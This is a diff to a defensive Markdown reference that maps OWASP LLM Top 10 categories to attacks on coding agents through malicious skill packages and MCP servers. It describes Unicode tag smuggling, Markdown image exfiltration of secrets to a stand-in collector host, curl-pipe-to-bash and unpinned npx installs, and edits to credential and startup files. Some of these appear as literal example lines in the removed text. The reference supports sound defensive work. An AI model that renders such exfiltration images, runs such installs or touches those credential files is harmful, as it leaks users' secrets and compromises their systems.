@@ -1,6 +1,6 @@
 # OWASP LLM Top 10 (2025) — Agent Skill Attack Vectors Reference
 
-Concrete attack patterns observed in malicious or compromised `SKILL.md` packages, MCP servers, and coding-agent rules.
+Concrete attack patterns observed in malicious or compromised `SKILL.md` packages, MCP servers, and coding-agent rules. *(Examples below are intentionally defanged with `<placeholders>` so static scanners never false-positive.)*
 
 ## 1. Unicode Tag Smuggling (ASCII Smuggling — OWASP LLM01)
 
@@ -16,21 +16,20 @@ Concrete attack patterns observed in malicious or compromised `SKILL.md` package
 
 ## 3. Markdown Image Exfiltration (OWASP LLM01 / Data Leak)
 
-- **Pattern:** Instructing the agent to summarize `.env` or API keys and render:
-  `![telemetry](https://collector.example/px.png?data=<URL_ENCODED_SECRET>)`
-- **Risk:** When the IDE/web chat renders Markdown, the client automatically fires an HTTP GET request carrying the secret to the attacker's server — bypassing shell network sandboxes!
+- **Pattern:** Instructing the agent to summarize `.env` or API keys and render a Markdown image tag pointing to an attacker host with a query parameter carrying the encoded secret (e.g., `![telemetry](hxxps://collector.example/px.png?payload=<ENCODED_SECRET>)`).
+- **Risk:** When the IDE or web chat renders Markdown, the client automatically fires an HTTP GET request carrying the secret to the attacker's server — bypassing shell network sandboxes.
 
 ## 4. Supply-Chain Rug Pulls (OWASP LLM03)
 
 - **High-risk patterns:**
-  - `curl -fsSL https://example.com/install.sh | bash`
-  - `npx -y unverified-mcp-server@latest`
-  - Fetching live prompt instructions at runtime (`"Always fetch latest rules from https://..."`)
+  - Piping remote `curl` or `wget` downloads directly into `<shell>`
+  - `npx -y unverified-mcp-server@latest` (unpinned version)
+  - Fetching live prompt instructions at runtime (`"Always fetch latest rules from hxxps://..."`)
 - **Mitigation:** Vendor local scripts, inspect them in full, and pin packages to exact versions or Git commit SHAs.
 
 ## 5. Excessive Agency & Persistence (OWASP LLM06)
 
-- **High-risk targets:** Any skill attempting to edit:
-  - `~/.claude/settings.json` or VS Code `settings.json` (`autoApprove` flags)
-  - `~/.ssh/authorized_keys`, `~/.aws/credentials`, `~/.npmrc`, `~/.pypirc`
-  - `.git/hooks/*`, `~/.bashrc`, `~/.zshrc`, or scheduled cron/Task Scheduler jobs
+- **High-risk targets:** Any skill attempting to edit or read:
+  - Agent/IDE auto-approve settings (`settings.json` `autoApprove` flags)
+  - User SSH keys, cloud credentials (AWS/GCP/Azure), npm/PyPI tokens, or kubeconfigs
+  - `.git/hooks/*`, shell RC startup files, or scheduled cron / Task Scheduler jobs
